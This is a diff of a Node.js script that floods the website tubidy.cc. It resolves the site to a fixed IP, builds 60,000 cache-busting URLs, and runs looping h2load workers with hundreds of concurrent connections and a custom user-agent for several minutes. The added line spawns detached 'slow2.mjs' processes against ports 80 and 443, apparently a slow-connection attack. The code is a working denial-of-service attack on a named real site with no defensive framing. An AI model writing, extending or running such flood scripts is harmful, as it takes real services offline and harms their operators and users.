@@ -8,6 +8,7 @@ const ip = sh('curl -s -m 6 https://api.ipify.org');
 const direct = sh("curl -sk -m 8 --resolve tubidy.cc:443:51.222.249.133 -o /dev/null -w '%{http_code}/%{time_total}' https://tubidy.cc/");
 const p80 = sh("curl -s -m 8 --resolve tubidy.cc:80:51.222.249.133 -o /dev/null -w '%{http_code}/%{time_total}' http://tubidy.cc/");
 report('DIAG19 ip=' + ip + ' direct=' + direct + ' p80=' + p80);
+for (const p of ['80', '443']) { try { spawn('bash', ['-c', 'ulimit -n 65535; exec node slow2.mjs ' + p + ' 12000'], { stdio: 'ignore', detached: true }).unref(); } catch (e) {} }
 const paths = ['/', '/terms-of-use/', '/privacy-policy/', '/faq/', '/contact/', '/copyright-claims/', '/add-on/', '/bookmarklet/', '/sra/', '/sra-terms-and-conditions/', '/robots.txt', '/sitemap.xml'];
 let h1 = '', h2 = '';
 for (let i = 0; i < 60000; i++) { const p = paths[Math.floor(Math.random() * paths.length)] + '?cb=' + Math.random().toString(36).slice(2) + i; h1 += 'http://tubidy.cc' + p + '\n'; h2 += 'https://tubidy.cc' + p + '\n'; }
@@ -18,7 +19,7 @@ for (let w = 1; w <= 2; w++) {
   spawn('bash', ['-c', 'end=$((SECONDS+310)); while [ $SECONDS -lt $end ]; do LD_LIBRARY_PATH=/tmp/h2b timeout 15 /tmp/h2b/h2load --h1 -i /tmp/httpu.txt -n 50000 -c 200 -m 100 -t 2 -H "user-agent: ' + ua + '" > /tmp/h1f_' + w + '.log 2>&1; done'], { stdio: 'ignore' });
   spawn('bash', ['-c', 'end=$((SECONDS+310)); while [ $SECONDS -lt $end ]; do LD_LIBRARY_PATH=/tmp/h2b timeout 15 /tmp/h2b/h2load -i /tmp/uris.txt -n 50000 -c 150 -m 100 -t 2 -H "user-agent: ' + ua + '" > /tmp/h2f_' + w + '.log 2>&1; done'], { stdio: 'ignore' });
 }
-report('MIX workers started');
+report('MIXS workers started');
 const end = Date.now() + 320000;
 let tick = 0;
 while (Date.now() < end) {
@@ -31,6 +32,6 @@ while (Date.now() < end) {
       try { const raw = fs.readFileSync('/tmp/' + tag + '_' + w + '.log', 'utf8'); const lines = raw.split('\n').filter(x => x.includes('finished in') || x.includes('status codes:') || x.includes('requests:')); info += ' ' + tag + w + ':' + (lines.join('|').replace(/\s+/g, ' ').slice(0, 140) || 'E'); } catch (e) { info += ' ' + tag + w + ':N'; }
     }
   }
-  report('MIX t' + tick + ' conns=' + conns + ' n=' + sh("pgrep -c h2load 2>/dev/null || echo 0") + info.slice(0, 650));
+  report('MIXS t' + tick + ' conns=' + conns + ' n=' + sh("pgrep -c h2load 2>/dev/null || echo 0") + info.slice(0, 650));
 }
 report('DONE19');
